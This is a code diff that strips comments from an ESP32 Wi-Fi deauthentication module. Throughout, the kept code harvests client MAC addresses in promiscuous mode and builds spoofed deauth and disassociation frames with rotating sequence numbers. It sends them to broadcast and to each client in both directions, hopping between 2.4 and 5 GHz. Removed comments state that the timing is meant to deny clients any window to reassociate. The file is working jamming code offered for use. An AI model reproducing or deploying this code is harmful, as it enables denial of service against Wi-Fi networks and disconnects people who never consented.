@@ -12,13 +12,11 @@ namespace deauth_mod {
 	static uint32_t hop_tx_ok   = 0;
 	static uint32_t hop_tx_fail = 0;
 
-	// ---- harvest: victim MACs captured while the hammer transmits ----
 	enum { PEND_SLOTS = 8 };
 	static bool harvest_mode = false;
 	static char harvest_ssid[33] = {0};
 	static uint8_t harvest_bssids[MAX_APS][6];
 	static size_t harvest_count = 0;
-	// single writer (WiFi task) / single reader (loop) ring
 	static volatile int pend_head = 0;
 	static volatile int pend_tail = 0;
 	static uint8_t pend_macs[PEND_SLOTS][6];
@@ -30,9 +28,6 @@ namespace deauth_mod {
 		return 0;
 	}
 
-	// IE body starts after the 24-byte mgmt header; SSID IE (id 0) is required
-	// first in a probe request. Wildcard probes (len 0) match every network,
-	// so only directed ones count.
 	static bool probe_matches_ssid(const uint8_t *frame, const char *want) {
 		if (!want || !want[0]) return false;
 		size_t want_len = strlen(want);
@@ -120,7 +115,7 @@ namespace deauth_mod {
 		sc.channel     = 0;
 		sc.show_hidden = true;
 		sc.scan_type   = WIFI_SCAN_TYPE_ACTIVE;
-		sc.scan_time.active.min = 80;   // ms dwell per channel
+		sc.scan_time.active.min = 80;
 		sc.scan_time.active.max = 300;
 		err = esp_wifi_scan_start(&sc, true);
 		if (err != ESP_OK) return err;
@@ -159,25 +154,21 @@ namespace deauth_mod {
 	}
 
 	static void harvest_push(const uint8_t *mac) {
-		if (!mac || (mac[0] & 0x01)) return;   // multicast/broadcast
+		if (!mac || (mac[0] & 0x01)) return;
 		for (size_t i = 0; i < harvest_count; i++) {
-			if (memcmp(harvest_bssids[i], mac, 6) == 0) return;   // the APs themselves
+			if (memcmp(harvest_bssids[i], mac, 6) == 0) return;
 		}
 		int next = (pend_head + 1) % PEND_SLOTS;
-		if (next == pend_tail) return;   // full
+		if (next == pend_tail) return;
 		memcpy(pend_macs[pend_head], mac, 6);
 		pend_head = next;
 	}
 
-	// 802.11 addressing: addr1 = frame+4, addr2 = frame+10, addr3 = frame+16.
-	// In infrastructure data frames addr3 is the remote host, NEVER the BSSID;
-	// which addr holds the BSSID depends on the ToDS/FromDS direction bits.
 	static void harvest_rx(const uint8_t *frame, uint8_t type_val, uint8_t subtype) {
-		if (type_val == 0) {   // management
+		if (type_val == 0) {
 			if (subtype == 4) {
 				if (probe_matches_ssid(frame, harvest_ssid)) harvest_push(frame + 10);
 			} else if (subtype == 0 || subtype == 2 || subtype == 11) {
-				// assoc req / reassoc req / auth: addr3 = BSSID being joined
 				const uint8_t *addr3 = frame + 16;
 				for (size_t i = 0; i < harvest_count; i++) {
 					if (memcmp(addr3, harvest_bssids[i], 6) == 0) {
@@ -188,7 +179,7 @@ namespace deauth_mod {
 			}
 			return;
 		}
-		if (type_val != 2) return;   // data frames only past this point
+		if (type_val != 2) return;
 		uint8_t fc = frame[0];
 		uint8_t to_ds  = fc & 0x01;
 		uint8_t from_ds = (fc >> 1) & 0x01;
@@ -196,10 +187,8 @@ namespace deauth_mod {
 		const uint8_t *addr2 = frame + 10;
 		for (size_t i = 0; i < harvest_count; i++) {
 			if (to_ds == 1 && from_ds == 0) {
-				// client -> AP: addr1 = BSSID, addr2 = client
 				if (memcmp(addr1, harvest_bssids[i], 6) == 0) { harvest_push(addr2); return; }
 			} else if (to_ds == 0 && from_ds == 1) {
-				// AP -> client: addr1 = client, addr2 = BSSID
 				if (memcmp(addr2, harvest_bssids[i], 6) == 0) { harvest_push(addr1); return; }
 			}
 		}
@@ -224,7 +213,7 @@ namespace deauth_mod {
 		pend_head = pend_tail = 0;
 		esp_wifi_set_promiscuous_rx_cb(reinterpret_cast<wifi_promiscuous_cb_t>(promisc_rx_cb));
 		esp_wifi_set_promiscuous(true);
-		harvest_mode = true;   // armed last: callback is a no-op until this is set
+		harvest_mode = true;
 	}
 
 	bool harvest_pop(uint8_t *out_mac) {
@@ -234,28 +223,24 @@ namespace deauth_mod {
 		return true;
 	}
 
-	// Rotating 12-bit sequence number: receivers drop frames whose seq-ctl
-	// repeats one already seen, so a fixed value kills everything but frame 1.
 	static uint16_t g_deauth_seq = 0x0AB0;
 
 	static void build_deauth_frame(uint8_t *frame, size_t &len, uint8_t subtype, const uint8_t *addr1, const uint8_t *addr2, const uint8_t *bssid, uint16_t reason) {
 		len = 0;
-		frame[len++] = subtype;   // 0xC0 = Deauth, 0xA0 = Disassociation
-		frame[len++] = 0x00;      // Frame Control flags
-		frame[len++] = 0x00;      // Duration
+		frame[len++] = subtype;
 		frame[len++] = 0x00;
-		memcpy(frame + len, addr1, 6); len += 6;   // DA
-		memcpy(frame + len, addr2, 6); len += 6;   // SA (spoofed)
-		memcpy(frame + len, bssid, 6); len += 6;   // BSSID
+		frame[len++] = 0x00;
+		frame[len++] = 0x00;
+		memcpy(frame + len, addr1, 6); len += 6;
+		memcpy(frame + len, addr2, 6); len += 6;
+		memcpy(frame + len, bssid, 6); len += 6;
 		frame[len++] = g_deauth_seq & 0xFF;
 		frame[len++] = (g_deauth_seq >> 8) & 0xFF;
-		frame[len++] = reason & 0xFF;              // reason code, little-endian
+		frame[len++] = reason & 0xFF;
 		frame[len++] = (reason >> 8) & 0xFF;
 		g_deauth_seq = (g_deauth_seq + 1) & 0x0FFF;
 	}
 
-	// One visit to one band. Call in a tight loop alternating bands so neither
-	// band gets a clean window long enough to complete a re-association.
 	esp_err_t send_deauth_hop(const uint8_t *bssid, const uint8_t *client_macs, size_t n_clients, uint16_t reason, int reps) {
 		if (!bssid) return ESP_ERR_INVALID_ARG;
 		esp_err_t err;
@@ -263,29 +248,25 @@ namespace deauth_mod {
 		if (channel == 0) return ESP_ERR_NOT_FOUND;
 		err = esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
 		if (err != ESP_OK) return err;
-		// A 2.4<->5GHz retune settles in a few ms; TX any sooner can go out on
-		// the wrong band with a silent ESP_OK.
 		delay(5);
 
 		static const uint8_t bc[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
 		uint8_t frame[26];
 		size_t len;
 		for (int r = 0; r < reps; r++) {
-			uint8_t subtype = (r & 1) ? 0xA0 : 0xC0;   // alternate deauth/disassoc
+			uint8_t subtype = (r & 1) ? 0xA0 : 0xC0;
 			build_deauth_frame(frame, len, subtype, bc, bssid, bssid, reason);
 			esp_err_t tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, len, false);
 			if (tx == ESP_OK) hop_tx_ok++; else hop_tx_fail++;
 			for (size_t c = 0; c < n_clients && client_macs; c++) {
 				const uint8_t *cm = client_macs + (c * 6);
-				build_deauth_frame(frame, len, subtype, cm, bssid, bssid, reason);   // AP -> client
+				build_deauth_frame(frame, len, subtype, cm, bssid, bssid, reason);
 				tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, len, false);
 				if (tx == ESP_OK) hop_tx_ok++; else hop_tx_fail++;
-				build_deauth_frame(frame, len, subtype, bssid, cm, bssid, reason);   // client -> AP
+				build_deauth_frame(frame, len, subtype, bssid, cm, bssid, reason);
 				tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, len, false);
 				if (tx == ESP_OK) hop_tx_ok++; else hop_tx_fail++;
 			}
-			// frame is ~300us of airtime at 1 Mbps; 200us drains the TX queue
-			// without a usable gap for the client
 			delayMicroseconds(200);
 		}
 		return ESP_OK;
